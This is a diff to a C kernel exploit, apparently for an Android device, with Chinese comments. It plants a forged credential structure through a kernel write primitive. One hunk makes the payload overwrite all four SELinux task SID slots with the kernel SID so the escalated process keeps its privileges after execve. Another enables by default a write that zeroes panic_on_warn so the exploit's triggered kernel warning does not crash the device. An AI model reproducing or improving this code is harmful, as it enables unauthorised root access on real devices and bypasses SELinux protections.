@@ -1593,12 +1593,24 @@ static void run_plant(unsigned long long target, int tag, int mode,
                 *(unsigned long long *)(payload + off + sec + 32) =
                     INIT_GROUPS_STATIC + g_slide;
             }
-            /* SELinux's cred blob offset comes from the profile: 0 when it
-             * is the only cred blob, 8 when landlock precedes it. */
-            *(unsigned int *)(payload + blob + SELINUX_CRED_OFF) =
-                SELINUX_SID_KERNEL;
-            *(unsigned int *)(payload + blob + SELINUX_CRED_OFF + 4) =
-                SELINUX_SID_KERNEL;
+            /*
+             * SELinux 的 cred blob 偏移来自 profile：0 表示它是唯一 blob，
+             * 8 表示 landlock 在前面。
+             *
+             * 必须写满 4 个 sid 槽位 —— struct task_security_struct 是
+             * { osid, sid, exec_sid, create_sid }，四个都是 u32：
+             *   osid       换 cred 时的旧 sid
+             *   sid        当前 sid，getenforce 之外的所有检查都看它
+             *   exec_sid   execve 后要切换到的 sid
+             *   create_sid 新建对象时的 sid
+             *
+             * 只写前两个的话，execve 之后进程会按 exec_sid（仍是原来的
+             * shell 域）重新打标，等于白提权 —— 而且 enforce=1 时立刻被拦。
+             * 参考实现就是一次写 4 个。
+             */
+            for (int i = 0; i < 4; i++)
+                *(unsigned int *)(payload + blob + SELINUX_CRED_OFF + i * 4) =
+                    SELINUX_SID_KERNEL;
             logf("[+] plant%d fake cred off=%#zx blob=%#zx sec=%#llx\n",
                  tag, off, blob, page + blob);
         }
@@ -2250,27 +2262,23 @@ int main(int argc, char **argv)
             int pow = read_panic_on_warn();
 
             /*
-             * 默认跳过。
+             * 这一步不能省：fake cred 的 payload 把 parent 写成 node 自身，
+             * timerqueue_del 开头的 WARN_ON_ONCE(RB_EMPTY_NODE) 必然触发，
+             * panic_on_warn=1 时当场 panic。
              *
-             * 日志停在 `burst hit=1` 之后、`reaped` 之前 —— 也就是 payload
-             * 刚写进内核的瞬间就重启了。这次 plant 的写入目标正是
-             * panic_on_warn 的地址，所以嫌疑就在这一步。
+             * 地址可信度已用真实 boot.img 验证：用 tools/extract 对
+             * /root/boot-rodin.img 重新推导，得到的 panic_on_warn /
+             * selinux_state / root_user 等全部与 kbuilds 里的值逐字节相同。
+             * 之前按 OPPO 那份 conf 怀疑它偏移是错的 —— 不是同一个厂商、
+             * 不是同一个 build，不能拿来当基准。
              *
-             * 参考实现对同一阶段的原话：「这个地址是从镜像推出来的，如果
-             * 偏了就是往内核 .data 里乱写 8 字节，观测上有几次重启正好落在
-             * 这个阶段，先关掉它做对照」—— 它自己也加了开关先关掉。
+             * pow == -1 表示读不到（shell 域没权限），不代表它是 1；
+             * 这种情况照样清零：清一个本来就是 0 的无害，漏清一个 1 必崩。
              *
-             * 还有两个加重因素：
-             *   1. panic_on_warn 是 int（4 字节），写原语只能写 8 字节，
-             *      必然连带清掉相邻 4 字节；那里若是别的变量就是副作用。
-             *   2. pow == -1 表示读不到，不代表它是 1。为了一个不确定的
-             *      风险去写一个可能偏的地址，不划算。
-             *
-             * 设 TIMER_FORCE_PANIC_STAGE=1 才写。
+             * TIMER_FORCE_PANIC_STAGE=0 可关闭（对照用）。
              */
-            if (!skip || strcmp(skip, "1"))
-                logf("[!] skip panic_on_warn (addr suspect; "
-                     "set TIMER_FORCE_PANIC_STAGE=1 to enable)\n");
+            if (skip && !strcmp(skip, "0"))
+                logf("[!] TIMER_FORCE_PANIC_STAGE=0: skip panic_on_warn\n");
             else if (pow != 0 && PANIC_ON_WARN_STATIC)
             {
                 if (stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
